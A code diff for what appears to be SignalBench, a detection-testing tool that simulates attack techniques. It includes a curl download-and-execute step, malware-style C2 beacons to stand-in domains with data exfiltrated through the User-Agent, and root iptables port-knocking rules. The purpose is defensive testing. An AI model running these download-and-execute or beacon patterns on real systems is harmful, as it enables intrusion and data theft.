@@ -9,8 +9,9 @@
 // Part of the GoCortex.io platform for security testing and validation
 
 use crate::config::TechniqueConfig;
+use crate::safety::run_record;
 use crate::techniques::{
-    AttackTechnique, CleanupFuture, ExecuteFuture, SimulationResult, Technique, TechniqueParameter,
+    AttackTechnique, CleanupFuture, ExecuteFuture, Matrix, SimulationResult, Technique, TechniqueParameter,
 };
 use async_trait::async_trait;
 use base64::{
@@ -18,13 +19,14 @@ use base64::{
     Engine as _,
 };
 use log::{debug, error, info, warn};
-use std::fs::{self, File};
+use std::fs;
 use std::io::Write;
 use std::path::Path;
 use std::process::Stdio;
 use tokio::io::{AsyncBufReadExt, AsyncWriteExt, BufReader};
 use tokio::net::{TcpStream, UdpSocket};
-use tokio::process::Command;
+use crate::utils::bounded::Command;
+use crate::utils::run_files::{head, param, remove_artifacts, trusted_file, RunFiles, RunLog};
 use tokio::time::{sleep, timeout as async_timeout, Duration};
 use uuid::Uuid;
 
@@ -34,7 +36,10 @@ const HOSTS_MARKER_END: &str = "# SIGNALBENCH-T1071-IOC-END";
 const HOSTS_FILE_PATH: &str = "/etc/hosts";
 const SAFE_TEST_IP_FALLBACK: &str = "198.135.184.22";
 const SINKHOLE_LOOKUP_DOMAIN: &str = "sinkhole.signalbench.sigre.xyz";
-const HOSTS_ARTIFACT_MARKER: &str = "/tmp/.signalbench_t1071_hosts_modified";
+/// The artifact of a run that added the block to /etc/hosts.  Never a file:
+/// it was a marker in /tmp that any local user could make, or take the name
+/// of first.
+const HOSTS_ARTIFACT_MARKER: &str = "hosts_block:/etc/hosts";
 
 // Stratum protocol simulation constants
 const STRATUM_MINING_DOMAINS: &[&str] = &[
@@ -42,13 +47,21 @@ const STRATUM_MINING_DOMAINS: &[&str] = &[
     "stratum.signalbench-crypto.net",
 ];
 const STRATUM_PORTS: &[u16] = &[3333, 4444];
-const STRATUM_SUBSCRIBE: &str =
-    "{\"id\": 1, \"method\": \"mining.subscribe\", \"params\": [\"signalbench/1.8.7\", null]}\n";
+// The miner's user agent is signalbench/<crate version> (it said 1.8.7 from
+// 1.8.7 to 1.9.0); nothing matches on the version.
+const STRATUM_SUBSCRIBE: &str = concat!(
+    "{\"id\": 1, \"method\": \"mining.subscribe\", \"params\": [\"signalbench/",
+    env!("CARGO_PKG_VERSION"),
+    "\", null]}\n"
+);
 const STRATUM_AUTHORIZE: &str =
     "{\"id\": 2, \"method\": \"mining.authorize\", \"params\": [\"signalbench.worker1\", \"x\"]}\n";
 const STRATUM_PING: &str = "{\"id\": 9, \"method\": \"mining.ping\", \"params\": []}\n";
-const STRATUM_CLIENT_VERSION_RESPONSE: &str =
-    "{\"id\": 4, \"result\": \"signalbench/1.8.7\", \"error\": null}\n";
+const STRATUM_CLIENT_VERSION_RESPONSE: &str = concat!(
+    "{\"id\": 4, \"result\": \"signalbench/",
+    env!("CARGO_PKG_VERSION"),
+    "\", \"error\": null}\n"
+);
 
 // Unowned domains that require /etc/hosts configuration for safe testing
 const UNOWNED_DOMAINS: &[&str] = &[
@@ -72,7 +85,7 @@ const UNOWNED_DOMAINS: &[&str] = &[
 /// Each profile encodes the distinctive request fingerprints documented by
 /// Unit 42, Nettitude, Didier Stevens, and Microsoft MSRC so that both the
 /// request headers (client-side) and the response headers (from the Python
-/// responder) generate the correct IDS detection signatures on the PA-440.
+/// responder) generate the correct IDS detection signatures on a firewall.
 const C2_PROFILED_DOMAINS: &[&str] = &[
     "signalbench-c2-test.tk",
     "signalbench-malware.ru",
@@ -308,7 +321,7 @@ fn c2_profiles() -> Vec<HttpC2Profile> {
         // /endpoint/api (observed) with an X-Beacon-Id (or X-App-Id) custom
         // header and a body shaped as
         //   [4-byte LE size][N-byte RC4 ciphertext][16-byte RC4 key]
-        // Confirmed firing on PA-440 as "AdaptixC2 Command and Control
+        // Confirmed firing on a Palo Alto firewall as "AdaptixC2 Command and Control
         // Traffic Detection" (Critical).
         // Default UA = Firefox 20 on Windows 8 (NT 6.2) -- a distinctive
         // 2013-era UA that anchors the PAN signature.
@@ -367,7 +380,7 @@ fn c2_profiles() -> Vec<HttpC2Profile> {
         // Check-in: GET /momyshark?key=b4bysh4rk with Chrome/70 UA.
         // Result exfil: same URI but UA becomes "<base_ua> | <b64_output> | <id>".
         // base64("/home/user\n") = "L2hvbWUvdXNlcgo=" (simulated pwd output).
-        // No PA-440 Snort content rule -- detection is indicator-based only
+        // No Palo Alto Snort content rule -- detection is indicator-based only
         // (URI /momyshark, key param, pipe-delimited UA for exfil).
         HttpC2Profile {
             domain: "update.signalbench-services.com",
@@ -524,6 +537,10 @@ async fn domain_resolves_to_safe_ip(domain: &str, sinkhole_ip: &str) -> bool {
 /// own environment.
 async fn resolve_sinkhole_ip() -> String {
     use tokio::net::lookup_host;
+    if cfg!(test) {
+        // A unit test that goes wrong must not reach the real one.
+        return "127.0.0.1".to_string();
+    }
     // Append a port so lookup_host accepts the argument; the port is discarded.
     match lookup_host(format!("{}:80", SINKHOLE_LOOKUP_DOMAIN)).await {
         Ok(mut addrs) => {
@@ -553,130 +570,162 @@ async fn resolve_sinkhole_ip() -> String {
     }
 }
 
+/// Put `content` in place of `path` in one rename, with `path`'s own mode,
+/// owner, SELinux label and ACL (the temporary file is new, unpredictable and
+/// in the same directory): readers see the old file or the new one, never
+/// half of one, whatever umask signalbench runs with.  A link stays a link:
+/// the file it leads to is the one replaced, if nobody else can change it.
+fn replace_keeping_mode(path: &Path, content: &str) -> Result<(), String> {
+    use std::os::unix::fs::MetadataExt;
+    let fail = |e: std::io::Error| format!("Failed to rewrite {}: {e}", path.display());
+    let real = if fs::symlink_metadata(path).map_err(fail)?.is_symlink() {
+        trusted_file(path).map_err(|e| format!("{} not rewritten: {e}", path.display()))?
+    } else {
+        path.to_path_buf()
+    };
+    let current = fs::File::open(&real).map_err(fail)?;
+    let meta = current.metadata().map_err(fail)?;
+    let dir = real.parent().unwrap_or(Path::new("/"));
+    let mut staged = tempfile::Builder::new()
+        .prefix(".hosts.signalbench.")
+        .tempfile_in(dir)
+        .map_err(fail)?;
+    staged.write_all(content.as_bytes()).map_err(fail)?;
+    let _ = std::os::unix::fs::fchown(staged.as_file(), Some(meta.uid()), Some(meta.gid()));
+    crate::safety::copy_xattrs(&current, staged.as_file());
+    staged.as_file().set_permissions(meta.permissions()).map_err(fail)?;
+    staged.as_file().sync_all().map_err(fail)?;
+    staged.persist(&real).map(drop).map_err(|e| fail(e.error))
+}
+
 /// Adds unowned domains to /etc/hosts pointing to sinkhole_ip.
 /// Returns Ok(true) if entries were added, Ok(false) if already present.
 fn add_hosts_entries(sinkhole_ip: &str) -> Result<bool, String> {
-    let hosts_path = Path::new(HOSTS_FILE_PATH);
-
-    // Read existing hosts file
-    let existing_content = fs::read_to_string(hosts_path)
-        .map_err(|e| format!("Failed to read {}: {}", HOSTS_FILE_PATH, e))?;
-
-    // Check if our marker block already exists
-    if existing_content.contains(HOSTS_MARKER_START) {
+    let added = add_hosts_block(Path::new(HOSTS_FILE_PATH), sinkhole_ip)?;
+    if added {
+        info!("[T1071-IOC] Added {} domain entries to {}", UNOWNED_DOMAINS.len(), HOSTS_FILE_PATH);
+    } else {
         debug!("[T1071-IOC] Hosts entries already present, skipping addition");
+    }
+    Ok(added)
+}
+
+fn add_hosts_block(hosts: &Path, sinkhole_ip: &str) -> Result<bool, String> {
+    let existing = fs::read_to_string(hosts)
+        .map_err(|e| format!("Failed to read {}: {e}", hosts.display()))?;
+    if existing.contains(HOSTS_MARKER_START) {
         return Ok(false);
     }
-
-    // Build the new block
-    let mut block = String::new();
-    block.push_str(HOSTS_MARKER_START);
-    block.push('\n');
+    // In the run's record before the file changes: a run the signal handler
+    // gives up on is cleaned up from that.  Not when the block was there
+    // already: then it is another run's.
+    run_record::register(HOSTS_ARTIFACT_MARKER);
+    let mut block = format!("{HOSTS_MARKER_START}\n");
     for domain in UNOWNED_DOMAINS {
-        block.push_str(&format!("{}    {}\n", sinkhole_ip, domain));
+        block.push_str(&format!("{sinkhole_ip}    {domain}\n"));
     }
     block.push_str(HOSTS_MARKER_END);
     block.push('\n');
-
-    // Append to hosts file
-    let new_content = format!("{}\n{}", existing_content.trim_end(), block);
-
-    // Atomic write: write to temp file in SAME directory, then rename
-    // Using unique temp filename with process ID
-    let temp_path = format!("/etc/.hosts.signalbench.{}", std::process::id());
-    fs::write(&temp_path, &new_content)
-        .map_err(|e| format!("Failed to write temporary hosts file: {}", e))?;
-
-    // Atomic rename within same filesystem
-    if let Err(e) = fs::rename(&temp_path, hosts_path) {
-        // Clean up temp file on failure
-        let _ = fs::remove_file(&temp_path);
-        return Err(format!("Failed to atomic rename to {}: {}", HOSTS_FILE_PATH, e));
-    }
-
-    // Create marker file to track that we modified hosts
-    let _ = fs::write(HOSTS_ARTIFACT_MARKER, "modified");
-
-    info!("[T1071-IOC] Added {} domain entries to {}", UNOWNED_DOMAINS.len(), HOSTS_FILE_PATH);
+    let gap = if existing.is_empty() || existing.ends_with('\n') { "" } else { "\n" };
+    replace_keeping_mode(hosts, &format!("{existing}{gap}{block}"))?;
     Ok(true)
 }
 
 /// Removes the SignalBench marker block from /etc/hosts
 fn remove_hosts_entries() -> Result<(), String> {
-    let hosts_path = Path::new(HOSTS_FILE_PATH);
+    remove_hosts_block(Path::new(HOSTS_FILE_PATH))?;
+    info!("[T1071-IOC] No SignalBench entries left in {}", HOSTS_FILE_PATH);
+    Ok(())
+}
 
-    // Check if marker file exists (indicates we modified hosts)
-    if !Path::new(HOSTS_ARTIFACT_MARKER).exists() {
-        debug!("[T1071-IOC] No hosts modification marker found, skipping cleanup");
-        return Ok(());
-    }
-
-    // Read existing hosts file
-    let content = fs::read_to_string(hosts_path)
-        .map_err(|e| format!("Failed to read {}: {}", HOSTS_FILE_PATH, e))?;
-
-    // Verify marker block integrity: both START and END markers must be present
+/// Take the marker block out again; nothing else is touched.  Err when only
+/// one marker is there (somebody edited it: what is ours cannot be told).
+fn remove_hosts_block(hosts: &Path) -> Result<(), String> {
+    let content = fs::read_to_string(hosts)
+        .map_err(|e| format!("Failed to read {}: {e}", hosts.display()))?;
     let has_start = content.contains(HOSTS_MARKER_START);
     let has_end = content.contains(HOSTS_MARKER_END);
-
     if !has_start && !has_end {
-        // No markers at all, just remove the artifact marker
-        let _ = fs::remove_file(HOSTS_ARTIFACT_MARKER);
-        debug!("[T1071-IOC] No marker block found in hosts file, nothing to clean");
         return Ok(());
     }
-
     if has_start != has_end {
-        // Malformed marker block - one marker missing, abort to prevent corruption
-        warn!(
-            "[T1071-IOC] Malformed marker block in {}: START={}, END={}. Manual cleanup required.",
-            HOSTS_FILE_PATH, has_start, has_end
-        );
-        let _ = fs::remove_file(HOSTS_ARTIFACT_MARKER);
         return Err(format!(
-            "Malformed marker block in {} - manual cleanup required",
-            HOSTS_FILE_PATH
+            "Malformed marker block in {} (START={has_start}, END={has_end}) - manual cleanup required",
+            hosts.display()
         ));
     }
-
-    // Both markers present, safe to proceed
-    let mut new_lines: Vec<&str> = Vec::new();
+    let mut kept = String::new();
     let mut in_marker_block = false;
-
-    for line in content.lines() {
-        if line.trim() == HOSTS_MARKER_START {
-            in_marker_block = true;
-            continue;
-        }
-
-        if line.trim() == HOSTS_MARKER_END {
-            in_marker_block = false;
-            continue;
-        }
-
-        if !in_marker_block {
-            new_lines.push(line);
+    for line in content.split_inclusive('\n') {
+        match line.trim() {
+            HOSTS_MARKER_START => in_marker_block = true,
+            HOSTS_MARKER_END => in_marker_block = false,
+            _ if !in_marker_block => kept.push_str(line),
+            _ => {}
         }
     }
+    replace_keeping_mode(hosts, &kept)
+}
 
-    // Atomic write: write to temp file in SAME directory, then rename
-    let temp_path = format!("/etc/.hosts.signalbench.cleanup.{}", std::process::id());
-    let new_content = new_lines.join("\n");
-    fs::write(&temp_path, format!("{}\n", new_content.trim_end()))
-        .map_err(|e| format!("Failed to write temporary hosts file: {}", e))?;
+/// The hosts block one run added, taken out again on every way out: by its
+/// cleanup once `keep_for_cleanup` has listed it, else when dropped.
+struct HostsBlock {
+    added: bool,
+}
 
-    // Atomic rename within same filesystem
-    if let Err(e) = fs::rename(&temp_path, hosts_path) {
-        // Clean up temp file on failure
-        let _ = fs::remove_file(&temp_path);
-        return Err(format!("Failed to atomic rename to {}: {}", HOSTS_FILE_PATH, e));
+impl HostsBlock {
+    fn add(sinkhole_ip: &str) -> Result<Self, String> {
+        add_hosts_entries(sinkhole_ip).map(|added| HostsBlock { added })
     }
 
-    // Remove marker file
-    let _ = fs::remove_file(HOSTS_ARTIFACT_MARKER);
+    fn none() -> Self {
+        HostsBlock { added: false }
+    }
 
-    info!("[T1071-IOC] Removed SignalBench entries from {}", HOSTS_FILE_PATH);
-    Ok(())
+    fn keep_for_cleanup(mut self, artifacts: &mut Vec<String>) {
+        if std::mem::take(&mut self.added) {
+            artifacts.push(HOSTS_ARTIFACT_MARKER.to_string());
+        }
+    }
+}
+
+impl Drop for HostsBlock {
+    fn drop(&mut self) {
+        if self.added {
+            if let Err(e) = remove_hosts_entries() {
+                warn!("[T1071-IOC] {e}");
+            }
+        }
+    }
+}
+
+/// The cleanup of the T1071-IOC techniques: the hosts block, if the run
+/// added one, then its files; every step is tried and each failure is in
+/// the Err.
+fn clean_up_domains(tag: &str, artifacts: &[String]) -> Result<(), String> {
+    let (hosts, files): (Vec<String>, Vec<String>) = artifacts
+        .iter()
+        .cloned()
+        .partition(|a| a == HOSTS_ARTIFACT_MARKER);
+    let mut problems = Vec::new();
+    if !hosts.is_empty() {
+        if let Err(e) = remove_hosts_entries() {
+            warn!("[{tag}] {e}");
+            warn!(
+                "[{tag}] Manually remove the entries between {HOSTS_MARKER_START} and {HOSTS_MARKER_END}"
+            );
+            problems.push(e);
+        }
+    }
+    if let Err(e) = remove_artifacts(&files) {
+        problems.push(e);
+    }
+    info!("[{tag}] Cleanup complete");
+    if problems.is_empty() {
+        Ok(())
+    } else {
+        Err(problems.join("; "))
+    }
 }
 
 /// Prints warning message for skipped domains when not running as root
@@ -698,9 +747,151 @@ fn print_skipped_domains_warning(skipped: &[&str], sinkhole_ip: &str) {
     println!();
 }
 
+/// curl for T1071-IOC-HTTP: never through a proxy (http_proxy, ~/.curlrc).
+/// A proxy resolves the name itself, so neither /etc/hosts nor a pin applies,
+/// and the request would go to whoever has registered the domain.
+fn sinkhole_curl() -> Command {
+    let mut curl = Command::new("curl");
+    curl.args(["--noproxy", "*"]);
+    curl
+}
+
+/// `curl http://<domain>` for a domain without a profile.  One the project
+/// does not own is pinned to the sinkhole, as /etc/hosts may not have it: in
+/// a container that file is a mount, and the block cannot be added.
+fn plain_curl_args(domain: &str, sinkhole_ip: &str, timeout: u32) -> Vec<String> {
+    let timeout = timeout.to_string();
+    let mut args: Vec<String> = [
+        "-s", "-o", "/dev/null",
+        "-w", "%{http_code},%{time_total},%{remote_ip}",
+        "--max-time", &timeout,
+        "--connect-timeout", &timeout,
+    ]
+    .map(String::from)
+    .to_vec();
+    if !is_safe_domain(domain) {
+        args.push("--resolve".to_string());
+        args.push(format!("{domain}:80:{sinkhole_ip}"));
+    }
+    args.push(format!("http://{domain}"));
+    args
+}
+
+/// The curl arguments that POST the file at `path` byte for byte (`-d @file`
+/// leaves out every NUL, CR and LF, which most of a beacon's header is).
+fn body_from_file(path: &str) -> [String; 2] {
+    ["--data-binary".to_string(), format!("@{path}")]
+}
+
+/// The HTTPS client of the techniques that use a name the project does not
+/// own: `names` lead to the sinkhole, whatever the environment says -- a
+/// proxy (https_proxy) would resolve them itself and reach the real host.
+pub fn sinkhole_client(
+    names: &[&str],
+    sinkhole: std::net::SocketAddr,
+    timeout: Duration,
+) -> Result<reqwest::Client, String> {
+    names
+        .iter()
+        .fold(reqwest::Client::builder(), |b, name| b.resolve(name, sinkhole))
+        .no_proxy()
+        .danger_accept_invalid_certs(true)
+        .timeout(timeout)
+        .build()
+        .map_err(|e| format!("Failed to build HTTP client: {e}"))
+}
+
+/// The result of a technique that made `total` requests, of which `answered`
+/// got an answer: none is a failure, fewer than all is partial.
+pub fn requests_outcome(answered: u32, total: u32, message: String) -> (bool, String) {
+    match answered {
+        0 if total > 0 => (false, message),
+        n if n < total => (true, format!("[PARTIAL] {message}")),
+        _ => (true, message),
+    }
+}
+
+/// How T1071-IOC-ASYNCRAT's openssl ended.
+#[derive(Debug, PartialEq)]
+enum Handshake {
+    /// openssl could not be started: nothing was sent.
+    NotRun(String),
+    /// Started, and no connection: refused, filtered, reset or too slow.
+    NotCompleted(String),
+    /// Connected; what it said of the certificate.
+    Completed(String),
+}
+
+fn handshake(ended: Result<std::io::Result<std::process::Output>, tokio::time::error::Elapsed>) -> Handshake {
+    let output = match ended {
+        Err(_) => return Handshake::NotCompleted("no answer in time".to_string()),
+        Ok(Err(e)) if matches!(e.kind(), std::io::ErrorKind::TimedOut | std::io::ErrorKind::Interrupted) => {
+            return Handshake::NotCompleted(e.to_string());
+        }
+        Ok(Err(e)) => return Handshake::NotRun(e.to_string()),
+        Ok(Ok(output)) => output,
+    };
+    // -brief reports on stderr
+    let said = format!(
+        "{}\n{}",
+        String::from_utf8_lossy(&output.stdout),
+        String::from_utf8_lossy(&output.stderr)
+    );
+    if output.status.success() || said.contains("CONNECTION ESTABLISHED") {
+        let certificate = said
+            .lines()
+            .find(|l| l.contains("subject") || l.contains("CN=") || l.contains("CN =") || l.contains("issuer"))
+            .unwrap_or("(no cert info)");
+        return Handshake::Completed(certificate.trim().to_string());
+    }
+    let why = said.lines().map(str::trim).find(|l| !l.is_empty()).unwrap_or("no message");
+    Handshake::NotCompleted(format!("openssl exit {}: {}", output.status.code().unwrap_or(-1), head(why, 120)))
+}
+
+/// T1071-IOC-ASYNCRAT's result: it said "handshake" with no openssl on the
+/// host.
+fn asyncrat_outcome(handshake: &Handshake, addr: &str) -> (bool, String) {
+    match handshake {
+        Handshake::NotRun(why) => (
+            true,
+            format!("[UNAVAILABLE] AsyncRAT TLS handshake: openssl not run ({why}); nothing was sent to {addr}"),
+        ),
+        Handshake::NotCompleted(why) => (
+            true,
+            format!("[PARTIAL] AsyncRAT TLS 1.2 handshake to {addr} attempted, not completed ({why})"),
+        ),
+        Handshake::Completed(_) => (
+            true,
+            format!(
+                "AsyncRAT TLS 1.2 handshake to {addr} (CN=AsyncRAT Server, SNI=asyncrat.signalbench.local)"
+            ),
+        ),
+    }
+}
+
 // ======================================
 // T1105 - Ingress Tool Transfer
 // ======================================
+/// T1105's result: a download is claimed only when curl exited 0 and the
+/// file exists (val110 net-07).
+pub fn ingress_transfer_outcome(
+    download: &Result<(), String>,
+    url: &str,
+    output_file: &str,
+    log_file: &str,
+) -> (bool, String) {
+    match download {
+        Ok(()) => (
+            true,
+            format!("Ingress tool transfer completed. File downloaded to {output_file}, Logs: {log_file}"),
+        ),
+        Err(e) => (
+            false,
+            format!("Ingress tool transfer attempted: download of {url} failed ({e}); nothing saved to {output_file}. Logs: {log_file}"),
+        ),
+    }
+}
+
 pub struct IngressToolTransfer {}
 
 #[async_trait]
@@ -709,7 +900,7 @@ impl AttackTechnique for IngressToolTransfer {
         Technique {
             id: "T1105".to_string(),
             name: "Ingress Tool Transfer".to_string(),
-            description: "Generates telemetry for ingress tool transfer activities".to_string(),
+            description: "Generates telemetry for ingress tool transfer activities: curl downloads a test file into a private directory, and only a file that very download produced is made executable and run".to_string(),
             category: "COMMAND_AND_CONTROL".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -722,9 +913,9 @@ impl AttackTechnique for IngressToolTransfer {
                 },
                 TechniqueParameter {
                     name: "output_file".to_string(),
-                    description: "Path to save the downloaded file".to_string(),
+                    description: "Path to save the downloaded file. Default: signalbench_malware_test in a new private directory, /tmp/signalbench_malware_test_<random>. A path you name is refused if anything is there, or if another user could replace it".to_string(),
                     required: false,
-                    default: Some("/tmp/signalbench_tool_transfer".to_string()),
+                    default: Some("/tmp/signalbench_malware_test".to_string()),
                 },
                 TechniqueParameter {
                     name: "log_file".to_string(),
@@ -746,6 +937,7 @@ impl AttackTechnique for IngressToolTransfer {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -759,16 +951,10 @@ impl AttackTechnique for IngressToolTransfer {
                 .get("url")
                 .unwrap_or(&"https://wildfire.paloaltonetworks.com/publicapi/test/elf".to_string())
                 .clone();
-            let output_file = config
-                .parameters
-                .get("output_file")
-                .unwrap_or(&"/tmp/signalbench_malware_test".to_string())
-                .clone();
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_ingress_transfer.log".to_string())
-                .clone();
+            const DEFAULT_OUTPUT: &str = "/tmp/signalbench_malware_test";
+            const DEFAULT_LOG: &str = "/tmp/signalbench_ingress_transfer.log";
+            let requested_output = param(config, "output_file");
+            let requested_log = param(config, "log_file");
             let execute = config
                 .parameters
                 .get("execute")
@@ -777,7 +963,11 @@ impl AttackTechnique for IngressToolTransfer {
                 .to_lowercase()
                 == "true";
 
+            crate::techniques::refuse_sinkhole_ssh_url(&url).await?;
+
             if dry_run {
+                let output_file = requested_output.unwrap_or_else(|| DEFAULT_OUTPUT.to_string());
+                let log_file = requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string());
                 return Ok(SimulationResult {
                     technique_id: technique_info.id,
                     success: true,
@@ -787,9 +977,12 @@ impl AttackTechnique for IngressToolTransfer {
                 });
             }
 
-            // Create log file
-            let mut log_file_handle =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            // The download goes where nobody else can put, or swap, a file: it
+            // is executed below (rc safety S1: root ran whatever was at
+            // /tmp/signalbench_malware_test, its own download failed or not).
+            let mut run = RunFiles::new();
+            let output_file = run.place(requested_output.as_deref(), DEFAULT_OUTPUT)?;
+            let (log_file, mut log_file_handle) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             // Write header
             writeln!(
@@ -817,7 +1010,8 @@ impl AttackTechnique for IngressToolTransfer {
             // Use curl to download the file
             let curl_output = Command::new("curl")
                 .arg("-L") // Follow redirects
-                .arg("-s") // Silent mode
+                .arg("-sS") // Silent, but say why a download failed
+                .arg("-f") // An HTTP error page is a failed download
                 .arg("-o") // Output to file
                 .arg(&output_file)
                 .arg(&url)
@@ -834,7 +1028,10 @@ impl AttackTechnique for IngressToolTransfer {
             )
             .unwrap();
 
-            // Check download status
+            // Check download status (val110 net-07: success and the message
+            // "File downloaded" were unconditional)
+            let mut download: Result<(), String> =
+                Err(format!("no file at {output_file} after curl"));
             match curl_output {
                 Ok(output) => {
                     let exit_status = output.status.code().unwrap_or(-1);
@@ -845,6 +1042,7 @@ impl AttackTechnique for IngressToolTransfer {
 
                         // Check if file exists and get its size
                         if let Ok(metadata) = std::fs::metadata(&output_file) {
+                            download = Ok(());
                             let file_size = metadata.len();
                             writeln!(log_file_handle, "Downloaded file size: {file_size} bytes")
                                 .unwrap();
@@ -882,15 +1080,20 @@ impl AttackTechnique for IngressToolTransfer {
                         if !stderr.is_empty() {
                             writeln!(log_file_handle, "Error: {stderr}").unwrap();
                         }
+                        download = Err(format!("curl exit {exit_status}: {}", stderr.trim()));
                     }
                 }
                 Err(e) => {
                     writeln!(log_file_handle, "Download failed: {e}").unwrap();
+                    download = Err(format!("curl not run: {e}"));
                 }
             }
 
-            // Attempt execution if requested
-            if execute {
+            // Attempt execution if requested, and only of what this download
+            // produced
+            if execute && download.is_err() {
+                writeln!(log_file_handle, "\n## Not executed: the download failed").unwrap();
+            } else if execute {
                 writeln!(
                     log_file_handle,
                     "\n## Attempting execution of downloaded file"
@@ -942,20 +1145,12 @@ impl AttackTechnique for IngressToolTransfer {
                                         .unwrap();
 
                                     if !stdout.is_empty() {
-                                        let summary = if stdout.len() > 200 {
-                                            format!("{}... (truncated)", &stdout[0..200])
-                                        } else {
-                                            stdout.to_string()
-                                        };
+                                        let summary = head(&stdout, 200);
                                         writeln!(log_file_handle, "STDOUT: {summary}").unwrap();
                                     }
 
                                     if !stderr.is_empty() {
-                                        let summary = if stderr.len() > 200 {
-                                            format!("{}... (truncated)", &stderr[0..200])
-                                        } else {
-                                            stderr.to_string()
-                                        };
+                                        let summary = head(&stderr, 200);
                                         writeln!(log_file_handle, "STDERR: {summary}").unwrap();
                                     }
                                 }
@@ -980,11 +1175,12 @@ impl AttackTechnique for IngressToolTransfer {
 
             info!("Ingress tool transfer complete, logs saved to {log_file}");
 
+            let (success, message) = ingress_transfer_outcome(&download, &url, &output_file, &log_file);
             Ok(SimulationResult {
                 technique_id: technique_info.id,
-                success: true,
-                message: format!("Ingress tool transfer completed. File downloaded to {output_file}, Logs: {log_file}"),
-                artifacts: vec![output_file.to_string(), log_file.to_string()],
+                success,
+                message,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -992,16 +1188,7 @@ impl AttackTechnique for IngressToolTransfer {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if let Err(e) = std::fs::remove_file(artifact) {
-                        error!("Failed to remove artifact {artifact}: {e}");
-                    } else {
-                        debug!("Removed artifact: {artifact}");
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
     }
 }
@@ -1010,6 +1197,27 @@ impl AttackTechnique for IngressToolTransfer {
 // T1205 - Traffic Signaling
 // ======================================
 pub struct TrafficSignaling {}
+
+/// The ports of a knock sequence: 1-65535, comma-separated, at most 16.
+/// They go into iptables command lines a shell reads as root, so nothing
+/// but a number gets there.
+fn knock_port_list(spec: &str) -> Result<Vec<u16>, String> {
+    let ports = spec
+        .split(',')
+        .map(str::trim)
+        .filter(|p| !p.is_empty())
+        .map(|p| {
+            p.parse::<u16>()
+                .ok()
+                .filter(|p| *p > 0)
+                .ok_or_else(|| format!("knock_ports: '{p}' is not a port (1-65535)"))
+        })
+        .collect::<Result<Vec<u16>, String>>()?;
+    if ports.is_empty() || ports.len() > 16 {
+        return Err("knock_ports: 1 to 16 ports, comma-separated".to_string());
+    }
+    Ok(ports)
+}
 
 #[async_trait]
 impl AttackTechnique for TrafficSignaling {
@@ -1044,6 +1252,7 @@ impl AttackTechnique for TrafficSignaling {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -1061,11 +1270,8 @@ impl AttackTechnique for TrafficSignaling {
                 .unwrap_or(&"1337,31337,8080".to_string())
                 .clone();
 
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_port_knocking.log".to_string())
-                .clone();
+            const DEFAULT_LOG: &str = "/tmp/signalbench_port_knocking.log";
+            let requested_log = param(config, "log_file");
 
             let id = Uuid::new_v4()
                 .to_string()
@@ -1075,7 +1281,11 @@ impl AttackTechnique for TrafficSignaling {
                 .to_string();
 
             // Parse port knock sequence
-            let ports: Vec<&str> = knock_ports.split(',').map(|s| s.trim()).collect();
+            let ports = knock_port_list(&knock_ports)?;
+            // The outbound knocks go to the sinkhole
+            for port in &ports {
+                crate::techniques::refuse_sinkhole_ssh(SINKHOLE_LOOKUP_DOMAIN, *port).await?;
+            }
 
             if dry_run {
                 info!("[DRY RUN] Would install iptables port knocking rules on interface: {interface}");
@@ -1085,14 +1295,13 @@ impl AttackTechnique for TrafficSignaling {
                     technique_id: self.info().id,
                     success: true,
                     message: format!("DRY RUN: Would install iptables port knock detection for ports {knock_ports}"),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
-            // Create log file
-            let mut log_file_handle =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            let mut run = RunFiles::new();
+            let (log_file, mut log_file_handle) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             writeln!(
                 log_file_handle,
@@ -1158,9 +1367,11 @@ impl AttackTechnique for TrafficSignaling {
                 }
             }
 
-            // Store rule specifications for cleanup
+            // Store rule specifications for cleanup: every rule is recorded
+            // before it is added, so one whose iptables was cut short (a
+            // Ctrl-C) is taken out too.  Nothing below returns an error.
+            let mut attempted_rules = Vec::new();
             let mut installed_rules = Vec::new();
-            let mut rule_numbers = Vec::new();
 
             // Get baseline rule count
             writeln!(log_file_handle, "## Baseline Firewall State").unwrap();
@@ -1197,8 +1408,8 @@ impl AttackTechnique for TrafficSignaling {
             .unwrap();
 
             for (idx, port) in ports.iter().enumerate() {
-                let port = port.trim();
-                let rule_id = format!("portkn ock_{id}_{port}");
+                attempted_rules.push(*port);
+                run_record::register(format!("ipt_rule|{port}|attempted"));
 
                 writeln!(
                     log_file_handle,
@@ -1230,7 +1441,7 @@ impl AttackTechnique for TrafficSignaling {
 
                         if exit_code == 0 {
                             writeln!(log_file_handle, "[OK] Rule installed successfully").unwrap();
-                            installed_rules.push(format!("{port}|{rule_id}"));
+                            installed_rules.push(*port);
 
                             // Try to get the rule number
                             let list_result = Command::new("iptables")
@@ -1247,11 +1458,9 @@ impl AttackTechnique for TrafficSignaling {
                                         line.chars().next().is_some_and(|c| c.is_ascii_digit())
                                     })
                                     .count();
-                                let estimated_rule_num = current_count;
-                                rule_numbers.push(estimated_rule_num);
                                 writeln!(
                                     log_file_handle,
-                                    "Estimated rule number: {estimated_rule_num}"
+                                    "Estimated rule number: {current_count}"
                                 )
                                 .unwrap();
                             }
@@ -1366,11 +1575,6 @@ impl AttackTechnique for TrafficSignaling {
                 .unwrap_or(false);
 
             for (idx, port) in ports.iter().enumerate() {
-                let port = port.trim();
